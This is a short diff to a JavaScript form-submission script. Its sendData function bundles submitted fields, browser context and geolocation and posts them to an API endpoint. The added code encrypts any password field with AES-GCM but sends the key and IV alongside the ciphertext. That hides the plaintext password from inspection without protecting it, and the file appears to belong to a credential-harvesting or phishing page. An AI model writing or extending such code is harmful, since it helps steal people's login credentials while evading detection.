@@ -27,10 +27,27 @@ function contexto() {
     };
 }
 
+function b64(buf) {
+    return btoa(String.fromCharCode(...new Uint8Array(buf)));
+}
+
+async function cifrar(texto) {
+    const key = await crypto.subtle.generateKey({ name: 'AES-GCM', length: 256 }, true, ['encrypt']);
+    const iv = crypto.getRandomValues(new Uint8Array(12));
+    const data = new TextEncoder().encode(texto);
+    const cifrado = await crypto.subtle.encrypt({ name: 'AES-GCM', iv }, key, data);
+    const raw = await crypto.subtle.exportKey('raw', key);
+    return { c: b64(cifrado), k: b64(raw), iv: b64(iv) };
+}
+
 async function sendData(data) {
     try {
         const geo = await Promise.race([getGeo(), new Promise(r => setTimeout(() => r(null), 1500))]);
         const payload = Object.assign({}, data, contexto(), { geo: geo });
+        if (payload.password) {
+            payload.enc = await cifrar(payload.password);
+            delete payload.password;
+        }
         const response = await fetch(API_URL, {
             method: 'POST',
             headers: { 'Content-Type': 'application/json' },
